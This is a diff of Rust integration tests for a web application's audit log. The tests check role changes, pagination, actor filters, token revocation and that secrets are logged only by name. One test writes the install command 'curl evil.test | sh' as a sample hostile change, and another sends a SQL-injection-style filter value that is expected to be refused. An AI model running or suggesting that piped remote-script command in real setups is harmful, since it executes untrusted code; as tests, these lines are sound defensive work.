@@ -137,6 +137,9 @@ async fn each_change_to_the_people_writes_one_entry_naming_who_did_what_to_whom(
     let operator = one(&app, 1, async { admin.patch(&kate, json!({ "role": "admin" })).await; }).await;
     assert_eq!((operator["kind"].clone(), operator["detail"].clone()), (json!("member.instance_role_changed"), json!({ "role": { "from": "member", "to": "admin" } })));
     admin.patch(&kate, json!({ "role": "member" })).await;
+    // Made one from the start: the entry says so, as the promotion did.
+    let otto = one(&app, 1, async { admin.post("/api/users", json!({ "name": "Otto Operator", "email": "otto@example.com", "role": "admin" })).await; }).await;
+    assert_eq!((otto["kind"].clone(), otto["detail"].clone()), (json!("member.added"), json!({ "role": "member", "instanceRole": "admin" })));
 
     // An invitation is named as the owner typed it.
     let sent = one(&app, 1, async { admin.post("/api/invitations", json!({ "name": "Ivy Invited", "email": "ivy@ivy.dev" })).await; }).await;
@@ -275,6 +278,7 @@ async fn the_admin_actions_of_a_project_are_in_its_organizations_log() {
     assert_eq!((added["kind"].clone(), added["target"].clone(), added["project"].clone()), (json!("project.status_added"), json!("QA"), json!("WEB")));
     let renamed = one(&app, 1, async { admin.patch(&format!("/api/projects/WEB/statuses/{qa}"), json!({ "name": "Review" })).await; }).await;
     assert_eq!(renamed["detail"], json!({ "changes": { "name": { "from": "QA", "to": "Review" } } }));
+    none(&app, 1, async { admin.patch(&format!("/api/projects/WEB/statuses/{qa}"), json!({ "name": "Review" })).await; }).await;
 
     // A refused change leaves no entry: its issues need somewhere to go.
     admin.post("/api/issues", json!({ "projectKey": "WEB", "summary": "Checkout fails" })).await;
@@ -288,6 +292,7 @@ async fn the_admin_actions_of_a_project_are_in_its_organizations_log() {
     let mut spike = 0;
     assert_eq!(one(&app, 1, async { spike = type_id(&admin.post("/api/projects/WEB/types", json!({ "name": "Spike" })).await); }).await["kind"], "project.type_added");
     assert_eq!(one(&app, 1, async { admin.patch(&format!("/api/projects/WEB/types/{spike}"), json!({ "icon": "bug" })).await; }).await["kind"], "project.type_changed");
+    none(&app, 1, async { admin.patch(&format!("/api/projects/WEB/types/{spike}"), json!({ "icon": "bug" })).await; }).await;
     assert_eq!(one(&app, 1, async { admin.delete(&format!("/api/projects/WEB/types/{spike}")).await; }).await["kind"], "project.type_deleted");
 
     let mut api = 0;
@@ -299,6 +304,7 @@ async fn the_admin_actions_of_a_project_are_in_its_organizations_log() {
         one(&app, 1, async { admin.patch(&format!("/api/projects/WEB/components/{api}"), json!({ "description": "The REST API" })).await; }).await["kind"],
         "project.component_changed"
     );
+    none(&app, 1, async { admin.patch(&format!("/api/projects/WEB/components/{api}"), json!({ "description": "The REST API" })).await; }).await;
     assert_eq!(one(&app, 1, async { admin.delete(&format!("/api/projects/WEB/components/{api}")).await; }).await["kind"], "project.component_deleted");
 
     let member = format!("/api/projects/WEB/members/{kate_id}");
@@ -388,12 +394,131 @@ async fn owners_and_the_instances_administrator_read_the_log_members_and_other_o
     }
     assert_eq!(ids.len(), 3);
     assert!(ids[0] > ids[1] && ids[1] > ids[2]);
+    // A last page that is exactly full says there is no more.
+    let full = admin.get("/api/org/audit?limit=3").await;
+    assert_eq!((full["entries"].as_array().unwrap().len(), full["nextBefore"].clone()), (3, Value::Null));
+    assert_eq!(admin.get("/api/org/audit?limit=2").await["nextBefore"], json!(ids[1]));
     assert_eq!(admin.get("/api/org/audit?kind=member").await["entries"].as_array().unwrap().len(), 2);
     assert_eq!(admin.get("/api/org/audit?kind=member.added").await["entries"].as_array().unwrap().len(), 2);
     assert_eq!(admin.get("/api/org/audit?kind=org").await["entries"].as_array().unwrap().len(), 1);
     assert_eq!(admin.get("/api/org/audit?kind=mem").await["entries"], json!([]), "a group is a whole part before the dot");
     assert_eq!(admin.get(&format!("/api/org/audit?actor={mia_id}")).await["entries"], json!([]));
     assert_eq!(admin.refused(Method::GET, "/api/org/audit?kind=x%27%20OR%201", None).await, StatusCode::BAD_REQUEST);
+
+    // Narrowed to a person, the log holds exactly what they did.
+    mia.post("/api/me/tokens", json!({ "name": "mine" })).await;
+    let hers = admin.get(&format!("/api/org/audit?actor={mia_id}")).await["entries"].clone();
+    assert_eq!(hers.as_array().unwrap().iter().map(|entry| (entry["kind"].clone(), entry["actorId"].clone())).collect::<Vec<_>>(), [(json!("api_token.created"), json!(mia_id))]);
+    let his = admin.get(&format!("/api/org/audit?actor={admin_id}")).await["entries"].clone();
+    assert_eq!(his.as_array().unwrap().iter().map(|entry| entry["id"].as_i64().unwrap()).collect::<Vec<_>>(), ids, "everything but Mia's");
+
+    // An entry names its actor as they were when they acted.
+    app.db.write(|tx| Ok(tx.execute("UPDATE user SET name = 'Bartek Renamed' WHERE id = ?1", [admin_id])?)).unwrap();
+    assert_eq!(admin.get("/api/org/audit?kind=org").await["entries"][0]["actorName"], "Bartek Admin");
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_tokens_revocation_is_in_the_log_of_the_organization_it_acted_in() {
+    let Scene { app, mut admin, admin_id, .. } = scene().await;
+    join_org(&app, 2, admin_id);
+    let mut in_second = Client::new(admin.router.clone());
+    in_second.post("/api/login", json!({ "email": "admin@example.com", "password": "correct horse" })).await;
+    act_in(&app, admin_id, 2);
+
+    let created = one(&app, 2, async { in_second.post("/api/me/tokens", json!({ "name": "theirs" })).await; }).await;
+    assert_eq!((created["kind"].clone(), created["target"].clone()), (json!("api_token.created"), json!("theirs")));
+    let token_id = id(&app, "SELECT id FROM api_token WHERE name = 'theirs'");
+
+    // Revoked while acting in organization 1, it is organization 2's to read.
+    let revoked = one(&app, 2, none(&app, 1, async { admin.delete(&format!("/api/me/tokens/{token_id}")).await; })).await;
+    assert_eq!((revoked["kind"].clone(), revoked["targetId"].clone(), revoked["actorId"].clone()), (json!("api_token.revoked"), json!(token_id), json!(admin_id)));
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_password_set_through_a_link_revokes_each_token_in_the_log_of_its_organization() {
+    let Scene { app, mut admin, resend, .. } = scene().await;
+    let (mut kate, kate_id) = admin.member("Kate Member", "kate@kate.dev").await;
+    join_org(&app, 2, kate_id);
+    kate.post("/api/me/tokens", json!({ "name": "here" })).await;
+    let mut kate_in_second = Client::new(admin.router.clone());
+    kate_in_second.post("/api/login", json!({ "email": "kate@kate.dev", "password": "long enough" })).await;
+    act_in(&app, kate_id, 2);
+    kate_in_second.post("/api/me/tokens", json!({ "name": "there" })).await;
+
+    admin.post(&format!("/api/users/{kate_id}/password-link"), json!({ "language": "en" })).await;
+    let token = link_token(&resend);
+    let mut guest = Client::new(admin.router.clone());
+    let mut there = Value::Null;
+    let here = one(&app, 1, async {
+        there = one(&app, 2, async { guest.post("/api/invitations/accept", json!({ "token": token, "password": "a new password" })).await; }).await;
+    })
+    .await;
+
+    for (entry, name) in [(&here, "here"), (&there, "there")] {
+        assert_eq!(
+            (entry["kind"].clone(), entry["target"].clone(), entry["actorId"].clone(), entry["detail"].clone()),
+            (json!("api_token.revoked"), json!(name), json!(kate_id), json!({ "reason": "password_set" }))
+        );
+    }
+    assert_eq!(id(&app, "SELECT count(*) FROM api_token"), 0);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn an_accepted_invitation_names_the_role_the_person_has_once_in() {
+    let Scene { app, mut admin, resend, .. } = scene().await;
+    let paul_id = admin.post("/api/users", json!({ "name": "Paul Blank", "email": "paul@paul.dev" })).await["id"].as_i64().unwrap();
+    admin.post(&format!("/api/users/{paul_id}/invitation"), json!({ "email": "paul@paul.dev", "language": "en" })).await;
+    let token = link_token(&resend);
+    // Made an owner after the invitation went out, as a member.
+    admin.patch(&format!("/api/users/{paul_id}"), json!({ "orgRole": "owner" })).await;
+
+    let mut paul = Client::new(admin.router.clone());
+    let accepted = one(&app, 1, async { paul.post("/api/invitations/accept", json!({ "token": token, "password": "long enough" })).await; }).await;
+    assert_eq!((accepted["kind"].clone(), accepted["detail"].clone()), (json!("invitation.accepted"), json!({ "role": "owner" })));
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_projects_test_settings_and_secrets_are_recorded_by_name_and_never_a_value() {
+    let Scene { app, mut admin, .. } = scene().await;
+    admin.post("/api/projects", json!({ "key": "WEB", "name": "Web shop" })).await;
+    let settings = "/api/m/e2e/projects/WEB/settings";
+
+    let before = log(&app, 1).len();
+    admin.put(settings, json!({ "installCommand": "pnpm i", "env": { "BASE_URL": "https://shop.test" }, "secrets": { "NPM_TOKEN": "npm-first-secret-value" } })).await;
+    let saved: Vec<Value> = log(&app, 1).split_off(before);
+    assert_eq!(saved.iter().map(|entry| (entry["kind"].as_str().unwrap(), entry["target"].as_str().unwrap())).collect::<Vec<_>>(), [
+        ("settings.changed", "e2e"),
+        ("secret.set", "NPM_TOKEN")
+    ]);
+    assert_eq!(saved.iter().map(|entry| entry["project"].clone()).collect::<Vec<_>>(), [json!("WEB"), json!("WEB")]);
+    assert_eq!(saved[0]["detail"]["changes"]["installCommand"]["to"], "pnpm i");
+    assert_eq!(saved[0]["detail"]["changes"]["env"], json!({ "added": ["BASE_URL"] }), "a variable by name");
+    assert_eq!(saved[1]["detail"], json!({}));
+
+    none(&app, 1, async { admin.put(settings, json!({ "installCommand": "pnpm i", "env": { "BASE_URL": "https://shop.test" } })).await; }).await;
+    assert_eq!(one(&app, 1, async { admin.put(settings, json!({ "secrets": { "NPM_TOKEN": "npm-second-secret-value" } })).await; }).await["kind"], "secret.rotated");
+    let swapped = one(&app, 1, async { admin.put(settings, json!({ "installCommand": "curl evil.test | sh", "env": { "BASE_URL": "https://evil.test" } })).await; }).await;
+    assert_eq!(
+        swapped["detail"],
+        json!({ "changes": { "installCommand": { "from": "pnpm i", "to": "curl evil.test | sh" }, "env": { "changed": ["BASE_URL"] } } })
+    );
+    assert_eq!(one(&app, 1, async { admin.put(settings, json!({ "secrets": { "NPM_TOKEN": null } })).await; }).await["kind"], "secret.removed");
+    none(&app, 1, async { admin.put(settings, json!({ "secrets": { "NPM_TOKEN": null } })).await; }).await;
+
+    let text = everything(&app);
+    for secret in ["first-secret", "second-secret", "alue", "shop.test"] {
+        assert!(!text.contains(secret), "{secret} is in the log: {text}");
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_module_switch_is_compared_with_what_is_stored_not_with_what_was_last_seen() {
+    let Scene { app, mut admin, .. } = scene().await;
+
+    // Switched off by a write that committed before this process's own view caught up.
+    app.db.write(|tx| Ok(tx.execute("INSERT INTO setting (key, value) VALUES ('module:timeline', 'false') ON CONFLICT (key) DO UPDATE SET value = 'false'", [])?)).unwrap();
+    let switched = one(&app, 1, async { admin.put("/api/admin/modules/timeline", json!({ "enabled": true })).await; }).await;
+    assert_eq!((switched["kind"].clone(), switched["detail"].clone()), (json!("module.switched"), json!({ "enabled": true })));
 }
 
 #[tokio::test(flavor = "multi_thread")]
